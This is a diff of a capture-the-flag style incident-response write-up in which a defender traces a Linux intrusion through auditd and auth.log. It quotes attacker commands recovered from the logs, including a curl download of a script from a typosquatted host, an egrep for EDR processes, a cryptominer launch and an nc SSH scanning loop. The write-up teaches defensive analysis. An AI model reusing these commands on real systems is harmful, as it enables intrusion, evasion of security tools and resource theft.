@@ -31,7 +31,7 @@ Run `systemd-detect-virt` to detect the system's cloud. What is the command's ou
 
 **Answer**: `amazon`
 
-**Why?**
+**Why?**  
 Running `systemd-detect-virt` in the terminal checks the hypervisor and virtualization environment of the host and outputs `amazon`.
 
 ![](../../assets/Pasted%20image%2020261109180227.png)
@@ -41,7 +41,7 @@ Now run `ps aux` and look for EDR or antivirus processes. What is the full path 
 
 **Answer**: `/var/lib/ultrasec/malscan`
 
-**Why?**
+**Why?**  
 Running `ps aux | grep -iE "scan"` lists the running processes matching `scan` and reveals `/bin/bash /var/lib/ultrasec/malscan` running as `root` (`PID 626`).
 
 ![](../../assets/Pasted%20image%2020261109180718.png)
@@ -51,7 +51,7 @@ What is the path of the script that initiated the "hostname" command?
 
 **Answer**: `/home/itsupport/debug.sh`
 
-**Why?**
+**Why?**  
 Searching `auditd` for `hostname` with `ausearch -i -x hostname` shows `ppid=3771` running from `cwd=/home/itsupport`. Querying `--pid 3771` shows `proctitle=bash debug.sh` inside `cwd=/home/itsupport`, giving the full path `/home/itsupport/debug.sh`.
 
 ![](../../assets/Pasted%20image%2020261109182837.png)
@@ -61,7 +61,7 @@ What was the last Discovery command launched by the script?
 
 **Answer**: `ps -eo pid,ppid,cmd,%mem,%cpu --sort=-%cpu`
 
-**Why?**
+**Why?**  
 Running `ausearch -i --ppid 3771` lists all child processes spawned by `debug.sh` in chronological order. The last discovery command executed right before `head -n 10` is `ps -eo pid,ppid,cmd,%mem,%cpu --sort=-%cpu`.
 
 ![](../../assets/Pasted%20image%2020261109183045.png)
@@ -73,7 +73,7 @@ Looking at the script content, what's the email of the script author?
 
 **Answer**: `greg@tryhackme.thm`
 
-**Why?**
+**Why?**  
 Navigating to `/home/itsupport/` and reading `debug.sh` (`cat debug.sh`) shows the comment at the top: `# Please contact the author, greg@tryhackme.thm`.
 
 ![](../../assets/Pasted%20image%2020261109183147.png)
@@ -83,7 +83,7 @@ From which domain was the Elastic agent downloaded?
 
 **Answer**: `artifacts.elastic.co`
 
-**Why?**
+**Why?**  
 Querying `auditd` for `wget` executions with `ausearch -i -x wget` shows `proctitle=wget https://artifacts.elastic.co/downloads/beats/elastic-agent/elastic-agent-9.1.3-linux-x86_64.tar.gz`, so the domain is `artifacts.elastic.co`.
 
 ![](../../assets/Pasted%20image%2020261109235109.png)
@@ -93,7 +93,7 @@ What is the full path to the downloaded "helper.sh" script?
 
 **Answer**: `/var/tmp/helper.sh`
 
-**Why?**
+**Why?**  
 Querying `auditd` for `curl` executions with `ausearch -i -x curl` shows `proctitle=curl http://drobbox-online.thm/helper.sh -o /var/tmp/helper.sh`, which saved the script to `/var/tmp/helper.sh`.
 
 ![](../../assets/Pasted%20image%2020261109235200.png)
@@ -103,7 +103,7 @@ Which of the downloaded files is more likely to be malicious: The one downloaded
 
 **Answer**: `curl`
 
-**Why?**
+**Why?**  
 Comparing `curl` vs `wget`, the `wget` command downloaded an official Elastic Agent package over HTTPS (`artifacts.elastic.co`), whereas the `curl` command downloaded a shell script (`helper.sh`) over plain HTTP from a typosquatted domain (`drobbox-online.thm`) directly into `/var/tmp/`, making `curl` the malicious one.
 
 ## Task 4.1
@@ -111,7 +111,7 @@ Which IP address managed to brute-force the exposed SSH?
 
 **Answer**: `45.9.148.125`
 
-**Why?**
+**Why?**  
 Navigating to `/home/ubuntu/scenario` and filtering `auth.log` for successful logins (`cat auth.log | grep -iE "Accepted"`) shows `Accepted password for root from 45.9.148.125` right after the SSH brute-force attack.
 
 ![](../../assets/Pasted%20image%2020261110001129.png)
@@ -121,7 +121,7 @@ Which command did the attacker use to list the last logged-in users?
 
 **Answer**: `last`
 
-**Why?**
+**Why?**  
 Inspecting the `audit.log` events in `/home/ubuntu/scenario` right after the attacker's SSH login (`ses=39`) shows the attacker running `id` followed immediately by `comm="last" exe="/usr/bin/last"` (`last`).
 
 ![](../../assets/Pasted%20image%2020261110002020.png)
@@ -131,7 +131,7 @@ Which three EDR processes did the attacker look for with `egrep`? (Format: proc1
 
 **Answer**: `ds_agent, falcon, sentinel`
 
-**Why?**
+**Why?**  
 Filtering `audit.log` for `egrep` (`cat audit.log | grep -iE "egrep"`) reveals `type=EXECVE ... a0="/bin/sh" a1="/usr/bin/egrep" a2="--color=auto" a3="falcon|sentinel|ds_agent"`. Put in alphabetical order, the three EDR processes are `ds_agent, falcon, sentinel`.
 
 ![](../../assets/Pasted%20image%2020261110002238.png)
@@ -141,7 +141,7 @@ What is the name of the malicious archive that was transferred via SCP?
 
 **Answer**: `kernupd.tar.gz`
 
-**Why?**
+**Why?**  
 We can review the `proctitle=` lines in `/home/ubuntu/scenario/audit.log` (`ausearch -i -if audit.log | grep proctitle=`) or search directly for `.tar.gz` archives (`cat audit.log | grep -iE ".tar.gz"`). Both show the attacker extracting `kernupd.tar.gz` into `/tmp/.apt` (`tar xzf kernupd.tar.gz -C /tmp/.apt`).
 
 ![](../../assets/Pasted%20image%2020261110004449.png)
@@ -157,7 +157,7 @@ What was the full command line used to launch the cryptominer?
 
 **Answer**: `nohup /tmp/.apt/kernupd/kernupd`
 
-**Why?**
+**Why?**  
 Searching the scenario `audit.log` for `kernupd` (`ausearch -i -if audit.log | grep kernupd`) shows that after extracting the archive and running `chmod +x /tmp/.apt/kernupd/kernupd`, the attacker launched the miner in the background using `proctitle=nohup /tmp/.apt/kernupd/kernupd`.
 
 ![](../../assets/Pasted%20image%2020261110004612.png)
@@ -167,7 +167,7 @@ Which IP address range did the attacker scan for an exposed SSH? (Format: IP1-IP
 
 **Answer**: `10.10.12.1-10.10.12.10`
 
-**Why?**
+**Why?**  
 Checking the `proctitle` entries in `/home/ubuntu/scenario/audit.log` shows a bash loop scanning port `22` with `nc`: `nohup bash -c for ip in 10.10.12.{1..10}; do nc -zvw1 $ip 22 2>&1 | grep succeeded; done`, which scans the range `10.10.12.1-10.10.12.10`.
 
 ![](../../assets/Pasted%20image%2020261110005320.png)
